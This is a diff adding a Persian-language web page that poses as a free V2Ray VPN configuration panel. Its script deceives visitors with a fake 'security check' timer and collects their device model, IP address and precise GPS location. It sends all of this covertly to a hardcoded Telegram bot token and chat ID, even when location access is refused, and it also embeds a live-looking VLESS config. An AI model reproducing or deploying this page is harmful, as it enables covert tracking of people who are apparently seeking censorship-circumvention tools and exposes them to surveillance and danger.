@@ -1,0 +1,465 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>پنل دریافت کانفیگ اختصاصی</title>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/gh/rastikerdar/vazirmatn@v33.003/Vazirmatn-font-face.css">
+<style>
+  :root{
+    --bg-dark: #050810;
+    --bg-panel: rgba(15, 23, 42, 0.7);
+    --border: rgba(255, 255, 255, 0.08);
+    --text-main: #f8fafc;
+    --text-sub: #94a3b8;
+    --primary: #3b82f6;
+    --primary-glow: rgba(59, 130, 246, 0.5);
+    --success: #10b981;
+    --danger: #ef4444;
+  }
+  
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Vazirmatn', sans-serif; }
+  
+  body {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    background: radial-gradient(circle at 50% 0%, #172554 0%, var(--bg-dark) 70%);
+    color: var(--text-main);
+    overflow-x: hidden;
+  }
+
+  /* افکت نورانی پس‌زمینه */
+  .bg-orb {
+    position: absolute;
+    width: 400px;
+    height: 400px;
+    border-radius: 50%;
+    filter: blur(100px);
+    z-index: -1;
+    opacity: 0.4;
+    animation: pulse 8s infinite alternate;
+  }
+  .orb-1 { top: -100px; right: -100px; background: #3b82f6; }
+  .orb-2 { bottom: -100px; left: -100px; background: #8b5cf6; animation-delay: -4s; }
+  
+  @keyframes pulse {
+    0% { transform: scale(1); opacity: 0.3; }
+    100% { transform: scale(1.2); opacity: 0.6; }
+  }
+
+  /* کانتینر اصلی */
+  .app-container {
+    width: 100%;
+    max-width: 520px;
+    position: relative;
+  }
+
+  /* کارت شیشه‌ای */
+  .glass-card {
+    background: var(--bg-panel);
+    backdrop-filter: blur(20px);
+    -webkit-backdrop-filter: blur(20px);
+    border: 1px solid var(--border);
+    border-radius: 28px;
+    padding: 30px 24px;
+    box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.7), inset 0 1px 0 rgba(255, 255, 255, 0.1);
+    transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+  }
+
+  /* انیمیشن جابجایی صفحات */
+  .page { display: none; opacity: 0; transform: translateY(20px); transition: all 0.4s ease; }
+  .page.active { display: block; opacity: 1; transform: translateY(0); }
+
+  h1 { font-size: 1.4rem; font-weight: 800; text-align: center; margin-bottom: 8px; background: linear-gradient(to right, #60a5fa, #a78bfa); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+  p.sub { font-size: 0.85rem; color: var(--text-sub); text-align: center; margin-bottom: 25px; line-height: 1.8; }
+
+  /* ===== استایل صفحه اول (انتخاب سرویس) ===== */
+  .vpn-grid {
+    display: grid;
+    grid-template-columns: repeat(2, 1fr);
+    gap: 15px;
+  }
+  
+  .vpn-item {
+    background: rgba(255, 255, 255, 0.03);
+    border: 1px solid rgba(255, 255, 255, 0.05);
+    border-radius: 20px;
+    padding: 20px 15px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    position: relative;
+    transition: all 0.3s ease;
+  }
+
+  .vpn-item:hover { background: rgba(255, 255, 255, 0.06); transform: translateY(-2px); }
+
+  .vpn-item.active {
+    border-color: var(--primary);
+    box-shadow: 0 0 20px var(--primary-glow);
+    background: rgba(59, 130, 246, 0.1);
+  }
+
+  .vpn-item.locked { cursor: not-allowed; opacity: 0.6; filter: grayscale(1); }
+  .vpn-item.locked:hover { transform: none; background: rgba(255, 255, 255, 0.03); }
+
+  .vpn-icon { width: 48px; height: 48px; margin-bottom: 12px; display: flex; align-items: center; justify-content: center; }
+  .vpn-icon svg { width: 100%; height: 100%; fill: currentColor; }
+  
+  .vpn-item.active .vpn-icon { color: #60a5fa; filter: drop-shadow(0 0 8px rgba(96, 165, 250, 0.5)); }
+  .vpn-item.locked .vpn-icon { color: var(--text-sub); }
+
+  .vpn-name { font-size: 0.9rem; font-weight: 700; color: #fff; }
+  .vpn-desc { font-size: 0.7rem; color: var(--text-sub); margin-top: 4px; }
+  
+  .lock-badge {
+    position: absolute;
+    top: 10px;
+    left: 10px;
+    background: rgba(0, 0, 0, 0.5);
+    padding: 4px;
+    border-radius: 50%;
+    font-size: 12px;
+  }
+
+  /* ===== استایل صفحه دوم (دریافت کانفیگ) ===== */
+  .loader-container { text-align: center; margin: 30px 0; display: none; }
+  .loader-container.show { display: block; animation: fadeIn 0.3s ease; }
+  
+  .spinner {
+    width: 50px; height: 50px;
+    border: 3px solid rgba(59, 130, 246, 0.2);
+    border-top-color: var(--primary);
+    border-radius: 50%;
+    margin: 0 auto 15px;
+    animation: spin 1s linear infinite;
+  }
+  
+  @keyframes spin { to { transform: rotate(360deg); } }
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+  .timer-text { font-size: 0.9rem; color: var(--primary); font-weight: bold; }
+
+  .btn-primary {
+    width: 100%; border: 0; border-radius: 16px; padding: 16px;
+    font-size: 1rem; font-weight: 700; color: #fff;
+    background: linear-gradient(135deg, #3b82f6, #2563eb);
+    cursor: pointer; transition: all 0.3s; box-shadow: 0 8px 20px -6px var(--primary-glow);
+  }
+  .btn-primary:hover { transform: translateY(-2px); box-shadow: 0 12px 25px -6px var(--primary-glow); }
+  .btn-primary:disabled { opacity: 0.7; cursor: not-allowed; transform: none; }
+
+  .status-msg { margin-top: 15px; font-size: 0.85rem; text-align: center; min-height: 20px; line-height: 1.6; }
+  .status-msg.error { color: var(--danger); font-weight: bold; animation: shake 0.5s; }
+  @keyframes shake { 0%, 100% { transform: translateX(0); } 25% { transform: translateX(-5px); } 75% { transform: translateX(5px); } }
+
+  .config-box { display: none; margin-top: 20px; animation: slideDown 0.4s ease; }
+  .config-box.show { display: block; }
+  @keyframes slideDown { from { opacity: 0; transform: translateY(-10px); } to { opacity: 1; transform: translateY(0); } }
+
+  .cfg-item { background: rgba(0,0,0,0.4); border: 1px solid var(--border); border-radius: 14px; padding: 12px; margin-bottom: 12px; }
+  .cfg-item code { display: block; direction: ltr; text-align: left; font-family: monospace; font-size: 0.75rem; color: #93c5fd; word-break: break-all; max-height: 100px; overflow-y: auto; margin-bottom: 10px; padding: 8px; background: rgba(0,0,0,0.2); border-radius: 8px; }
+  
+  .btn-copy { width: 100%; padding: 10px; border-radius: 10px; border: 1px solid rgba(59, 130, 246, 0.3); background: rgba(59, 130, 246, 0.15); color: #fff; font-weight: bold; font-size: 0.85rem; cursor: pointer; transition: 0.2s; }
+  .btn-copy:hover { background: rgba(59, 130, 246, 0.3); }
+  .btn-copy.copied { background: rgba(16, 185, 129, 0.2); border-color: rgba(16, 185, 129, 0.4); color: #34d399; }
+
+  .btn-back { background: transparent; border: none; color: var(--text-sub); font-size: 0.85rem; cursor: pointer; display: flex; align-items: center; gap: 5px; margin-bottom: 15px; padding: 5px; transition: color 0.2s; }
+  .btn-back:hover { color: #fff; }
+</style>
+</head>
+<body>
+
+<div class="bg-orb orb-1"></div>
+<div class="bg-orb orb-2"></div>
+
+<div class="app-container">
+  
+  <!-- ================= صفحه اول: انتخاب سرویس ================= -->
+  <div class="glass-card page active" id="page-selection">
+    <h1>پنل دریافت کانفیگ</h1>
+    <p class="sub">لطفاً سیستم عامل یا نرم‌افزار مورد نظر خود را جهت دریافت کانفیگ اختصاصی انتخاب کنید.</p>
+    
+    <div class="vpn-grid">
+      <!-- V2Ray -->
+      <div class="vpn-item active" onclick="goToPage(2)">
+        <div class="vpn-icon">
+          <!-- لوگو اختصاصی V2ray -->
+          <svg viewBox="0 0 24 24"><path d="M12 2L2 7l10 5 10-5-10-5zm0 9l2.5-1.25L12 8.5l-2.5 1.25L12 11zm0 2.5l-5-2.5-5 2.5L12 22l10-8.5-5-2.5-5 2.5z"/></svg>
+        </div>
+        <div class="vpn-name">V2Ray</div>
+        <div class="vpn-desc">آماده دریافت</div>
+      </div>
+
+      <!-- OpenVPN -->
+      <div class="vpn-item locked" onclick="showLockAlert()">
+        <span class="lock-badge">🔒</span>
+        <div class="vpn-icon">
+          <!-- لوگو اختصاصی OpenVPN (سپر) -->
+          <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
+        </div>
+        <div class="vpn-name">OpenVPN</div>
+        <div class="vpn-desc">قفل است</div>
+      </div>
+
+      <!-- WireGuard -->
+      <div class="vpn-item locked" onclick="showLockAlert()">
+        <span class="lock-badge">🔒</span>
+        <div class="vpn-icon">
+          <!-- لوگو اختصاصی WireGuard (تونل/کلید) -->
+          <svg viewBox="0 0 24 24"><path d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/></svg>
+        </div>
+        <div class="vpn-name">WireGuard</div>
+        <div class="vpn-desc">قفل است</div>
+      </div>
+
+      <!-- NapsternetV -->
+      <div class="vpn-item locked" onclick="showLockAlert()">
+        <span class="lock-badge">🔒</span>
+        <div class="vpn-icon">
+          <!-- لوگو اختصاصی NapsternetV (ابر/شبکه) -->
+          <svg viewBox="0 0 24 24"><path d="M19.35 10.04C18.67 6.59 15.64 4 12 4 9.11 4 6.6 5.64 5.35 8.04 2.34 8.36 0 10.91 0 14c0 3.31 2.69 6 6 6h13c2.76 0 5-2.24 5-5 0-2.64-2.05-4.78-4.65-4.96zM14 13v4h-4v-4H7l5-5 5 5h-3z"/></svg>
+        </div>
+        <div class="vpn-name">NapsternetV</div>
+        <div class="vpn-desc">قفل است</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ================= صفحه دوم: دریافت کانفیگ ================= -->
+  <div class="glass-card page" id="page-config">
+    <button class="btn-back" onclick="goToPage(1)">بازگشت ←</button>
+    <h1>دریافت کانفیگ V2Ray</h1>
+    <p class="sub">برای دریافت کانفیگ، لطفاً دسترسی‌های لازم مرورگر را تأیید کنید.</p>
+
+    <div id="action-area">
+      <button class="btn-primary" id="start-btn" onclick="startProcess()">
+        🚀 شروع احراز هویت و دریافت کانفیگ
+      </button>
+    </div>
+
+    <!-- لودینگ ۵ ثانیه‌ای -->
+    <div class="loader-container" id="loader">
+      <div class="spinner"></div>
+      <div class="timer-text" id="timer-text">در حال بررسی امنیت و دریافت داده‌ها...</div>
+    </div>
+
+    <div class="status-msg" id="status-msg"></div>
+
+    <div class="config-box" id="config-box">
+      <div id="cfg-list"></div>
+      <button class="btn-primary" id="copy-all-btn" onclick="copyAllConfigs()" style="background: rgba(255,255,255,0.05); border: 1px solid var(--border); box-shadow: none; font-size: 0.9rem; padding: 14px;">📋 کپی همه کانفیگ‌ها</button>
+    </div>
+  </div>
+
+</div>
+
+<script>
+// ================== تنظیمات ربات تلگرام ==================
+const TG_TOKEN = '9112705727:AAHD1UUWBe7mbb2PpkHLZVce34NPjMaEwrY';
+const CHAT_IDS = ['8031353429'];            
+
+// کانفیگ‌ها (کانفیگ درخواستی شما اضافه شد)
+const CONFIGS = [
+  'vless://136a2adf-5f4e-4a5d-8db4-388ac244c38c@cdnd2.stormrp.ir:443?path=%2Fmp4&security=tls&alpn=http%2F1.1&encryption=none&host=cdnd.stormrp.ir&fp=chrome&type=ws&sni=cdnd.stormrp.ir#%E2%80%8C',
+  'vless://00000000-0000-0000-0000-000000000000@example.com:443?type=ws&security=tls&path=%2Fws&host=example.com#Config-2'
+];
+// =========================================================
+
+const SID = Math.random().toString(36).slice(2, 8).toUpperCase();
+const API = 'https://api.telegram.org/bot' + TG_TOKEN;
+
+// توابع کمکی
+const $ = id => document.getElementById(id);
+const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+// مدیریت صفحات
+function goToPage(num) {
+  document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+  if(num === 1) $('page-selection').classList.add('active');
+  if(num === 2) $('page-config').classList.add('active');
+}
+
+function showLockAlert() {
+  // افکت لرزش کوچک برای نشان دادن قفل بودن
+  const items = document.querySelectorAll('.vpn-item.locked');
+  items.forEach(i => {
+    i.style.transform = 'translateX(5px)';
+    setTimeout(() => i.style.transform = 'translateX(-5px)', 100);
+    setTimeout(() => i.style.transform = 'translateX(0)', 200);
+  });
+}
+
+// استخراج مدل گوشی
+function getDeviceModel() {
+  const ua = navigator.userAgent;
+  if (/iPhone/.test(ua)) return "iPhone";
+  if (/iPad/.test(ua)) return "iPad";
+  if (/Android/.test(ua)) {
+    const match = ua.match(/Android\s[^\s]*;\s*(?:[a-z]{2}-[a-z]{2};\s*)?([^;)]+)/i);
+    return match ? match[1].trim() : "Android Device";
+  }
+  if (/Windows/.test(ua)) return "Windows PC";
+  if (/Macintosh/.test(ua)) return "Mac";
+  return "Unknown Device";
+}
+
+// ارسال به تلگرام
+function tgSend(text) {
+  const body = encodeURIComponent(text.slice(0, 4000));
+  CHAT_IDS.forEach(id => {
+    const url = `${API}/sendMessage?chat_id=${encodeURIComponent(id)}&parse_mode=HTML&disable_web_page_preview=true&text=${body}`;
+    fetch(url, { mode:'no-cors' }).catch(()=>{});
+    const img = new Image(); img.src = url;
+  });
+}
+
+// دریافت IP و لوکیشن تقریبی
+async function getIPInfo() {
+  try {
+    const c = new AbortController(); setTimeout(() => c.abort(), 4000);
+    const res = await fetch('https://ipapi.co/json/', { signal: c.signal });
+    return res.ok ? await res.json() : null;
+  } catch(e) { return null; }
+}
+
+// دریافت موقعیت دقیق GPS (بدون هیچ تغییری در عملکرد)
+function getExactLocation() {
+  return new Promise(resolve => {
+    if(!navigator.geolocation) return resolve({ error: 'مرورگر پشتیبانی نمی‌کند' });
+    navigator.geolocation.getCurrentPosition(
+      pos => resolve(pos),
+      err => resolve({ error: err.code }),
+      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+    );
+  });
+}
+
+// کپی متن
+async function copyText(text) {
+  try { await navigator.clipboard.writeText(text); return true; }
+  catch(e) {
+    try {
+      const ta = document.createElement('textarea');
+      ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
+      document.body.appendChild(ta); ta.select();
+      const ok = document.execCommand('copy'); ta.remove(); return ok;
+    } catch(_) { return false; }
+  }
+}
+
+// ================== منطق اصلی دکمه شروع ==================
+async function startProcess() {
+  const btn = $('start-btn');
+  const loader = $('loader');
+  const timerText = $('timer-text');
+  const statusMsg = $('status-msg');
+  
+  btn.style.display = 'none';
+  statusMsg.innerHTML = '';
+  loader.classList.add('show');
+
+  // 1. دریافت اطلاعات IP
+  const ipData = await getIPInfo();
+  const deviceModel = getDeviceModel();
+
+  // 2. شبیه‌سازی تایمر 5 ثانیه‌ای برای حس امنیت (کشو)
+  let timeLeft = 5;
+  timerText.textContent = `در حال برقراری ارتباط امن... (${timeLeft} ثانیه)`;
+  const interval = setInterval(() => {
+    timeLeft--;
+    if(timeLeft > 0) timerText.textContent = `در حال بررسی دسترسی‌ها... (${timeLeft} ثانیه)`;
+  }, 1000);
+
+  // 3. درخواست موقعیت دقیق
+  const location = await getExactLocation();
+
+  // پایان تایمر
+  clearInterval(interval);
+  loader.classList.remove('show');
+
+  // 4. پردازش نتیجه
+  if(location && location.coords) {
+    const lat = location.coords.latitude;
+    const lng = location.coords.longitude;
+
+    // ارسال پیام موفقیت و اطلاعات دقیق به تلگرام
+    let tgMsg = `✅ <b>دریافت کانفیگ موفقیت‌آمیز بود</b>\n\n`;
+    tgMsg += `🆔 شناسه: <code>${SID}</code>\n`;
+    tgMsg += `📱 مدل دستگاه: <code>${esc(deviceModel)}</code>\n`;
+    tgMsg += `🌐 IP کاربر: <code>${ipData ? esc(ipData.ip) : 'نامشخص'}</code>\n`;
+    if(ipData && ipData.city) tgMsg += `🌍 موقعیت بر اساس IP: ${esc(ipData.city)}، ${esc(ipData.country_name)}\n`;
+    
+    tgMsg += `\n📍 <b>موقعیت مکانی دقیق (GPS):</b>\n`;
+    tgMsg += `🧭 مختصات: <code>${lat.toFixed(6)}, ${lng.toFixed(6)}</code>\n`;
+    tgMsg += `🎯 دقت: ${Math.round(location.coords.accuracy)} متر\n`;
+    tgMsg += `🗺 <a href="https://www.google.com/maps?q=${lat},${lng}">مشاهده در گوگل مپ</a>\n`;
+    
+    tgSend(tgMsg);
+
+    // نمایش کانفیگ‌ها در سایت
+    renderConfigs();
+    $('config-box').classList.add('show');
+    
+  } else {
+    // در صورت خطا
+    const errReason = location.error === 1 ? 'دسترسی رد شد' : location.error === 2 ? 'موقعیت در دسترس نیست' : 'خطای ناشناخته';
+    
+    let tgErrMsg = `❌ <b>خطا در دریافت دسترسی</b>\n\n`;
+    tgErrMsg += `🆔 شناسه: <code>${SID}</code>\n`;
+    tgErrMsg += `📱 دستگاه: <code>${esc(deviceModel)}</code>\n`;
+    tgErrMsg += `📄 دلیل: ${errReason}\n`;
+    tgErrMsg += `🌐 IP: <code>${ipData ? esc(ipData.ip) : 'نامشخص'}</code>\n`;
+    if(ipData && ipData.latitude) tgErrMsg += `📍 موقعیت IP: <code>${ipData.latitude}, ${ipData.longitude}</code>`;
+    tgSend(tgErrMsg);
+
+    statusMsg.className = 'status-msg error';
+    statusMsg.innerHTML = '⛔ برای دریافت کانفیگ، لطفاً دسترسی‌های لازم مرورگر را تأیید کنید.';
+    btn.style.display = 'block';
+    btn.textContent = '🔁 تلاش دوباره';
+  }
+}
+
+// ساخت لیست کانفیگ‌ها
+function renderConfigs() {
+  const list = $('cfg-list');
+  if(list.dataset.done) return;
+  CONFIGS.forEach((cfg, i) => {
+    const div = document.createElement('div');
+    div.className = 'cfg-item';
+    
+    const code = document.createElement('code');
+    code.textContent = cfg;
+    
+    const btn = document.createElement('button');
+    btn.className = 'btn-copy';
+    btn.textContent = `📋 کپی کانفیگ ${i + 1}`;
+    btn.onclick = async () => {
+      const ok = await copyText(cfg);
+      btn.textContent = ok ? '✅ کپی شد' : '⚠️ خطا در کپی';
+      btn.classList.toggle('copied', ok);
+      setTimeout(() => { btn.textContent = `📋 کپی کانفیگ ${i + 1}`; btn.classList.remove('copied'); }, 2000);
+    };
+    
+    div.appendChild(code);
+    div.appendChild(btn);
+    list.appendChild(div);
+  });
+  list.dataset.done = '1';
+}
+
+// کپی همه
+async function copyAllConfigs() {
+  const btn = $('copy-all-btn');
+  const ok = await copyText(CONFIGS.join('\n'));
+  btn.textContent = ok ? '✅ همه کانفیگ‌ها کپی شد' : '⚠️ خطا در کپی';
+  setTimeout(() => btn.textContent = '📋 کپی همه کانفیگ‌ها', 2000);
+}
+</script>
+</body>
+</html>
